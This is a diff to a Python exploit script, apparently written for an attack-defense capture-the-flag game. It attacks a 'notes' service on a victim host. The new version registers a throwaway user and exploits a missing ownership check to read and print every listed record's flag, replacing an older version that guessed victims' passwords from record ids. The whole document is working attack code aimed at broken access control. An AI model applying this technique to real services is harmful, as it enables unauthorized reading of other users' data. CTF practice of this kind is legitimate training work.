@@ -1,6 +1,7 @@
 import json
 import os
 import re
+import secrets
 import sys
 import urllib.error
 import urllib.request
@@ -8,13 +9,6 @@ import urllib.request
 URL = os.environ.get("ATTACK_DATA_URL", "http://127.0.0.1:8083/attack_data")
 SERVICE = "notes"
 RECORD = re.compile(r"^[0-9a-f]{16}$")
-
-
-def password_for(record_id):
-    # The checker stores each record under the password derived from its flag,
-    # and the record id is the first half of that same digest, so the record id
-    # is the sign-in password.
-    return record_id[:16]
 
 
 def call(base, method, path, body=None, token=None):
@@ -38,32 +32,51 @@ def main(argv):
     port = 18001
     if "--port" in argv:
         port = int(argv[argv.index("--port") + 1])
-    base = f"http://127.0.0.1:{port}"
-    with urllib.request.urlopen(URL, timeout=10) as resp:
-        data = json.loads(resp.read())
+    base = f"http://{victim}:{port}"
+    try:
+        with urllib.request.urlopen(URL, timeout=10) as resp:
+            data = json.loads(resp.read())
+    except (urllib.error.URLError, OSError, ValueError) as err:
+        print(f"cannot read the attack data: {err}", file=sys.stderr)
+        return 1
     records = data.get(SERVICE, {}).get(victim, [])
     if not isinstance(records, list):
         records = []
-    stolen = 0
-    for record in records:
-        if not isinstance(record, dict):
-            continue
-        user, rid = record.get("user"), record.get("record")
-        if not isinstance(user, str) or not isinstance(rid, str) or not RECORD.match(rid):
-            continue
-        password = password_for(rid)
-        status, _ = call(base, "POST", "/api/users", {"username": user, "password": password})
+    # The sploit signs in as a user of its own, not as the victim, and reads
+    # every record through the owner check the service is missing.
+    username = f"sploit-{secrets.token_hex(6)}"
+    password = secrets.token_hex(12)
+    try:
+        status, _ = call(base, "POST", "/api/users",
+                         {"username": username, "password": password})
         if status not in (201, 409):
-            continue
-        status, session = call(base, "POST", "/api/session", {"username": user, "password": password})
+            print(f"cannot register the sploit user: {status}", file=sys.stderr)
+            return 1
+        status, session = call(base, "POST", "/api/session",
+                               {"username": username, "password": password})
         if status != 200 or "token" not in session:
-            continue
-        status, note = call(base, "GET", f"/api/records/{rid}", token=session["token"])
-        if status != 200 or not isinstance(note.get("text"), str):
-            continue
-        print(note["text"])
-        stolen += 1
-    return 0 if stolen else 1
+            print(f"cannot sign in as the sploit user: {status}", file=sys.stderr)
+            return 1
+        token = session["token"]
+        stolen = 0
+        for record in records:
+            if not isinstance(record, dict):
+                continue
+            rid = record.get("record")
+            if not isinstance(rid, str) or not RECORD.match(rid):
+                continue
+            status, note = call(base, "GET", f"/api/records/{rid}", token=token)
+            if status != 200 or not isinstance(note, dict) or not isinstance(note.get("text"), str):
+                continue
+            print(note["text"])
+            stolen += 1
+    except (urllib.error.URLError, OSError) as err:
+        print(f"cannot reach {victim}: {err}", file=sys.stderr)
+        return 1
+    if not stolen:
+        print("no flag stolen", file=sys.stderr)
+        return 1
+    return 0
 
 
 if __name__ == "__main__":
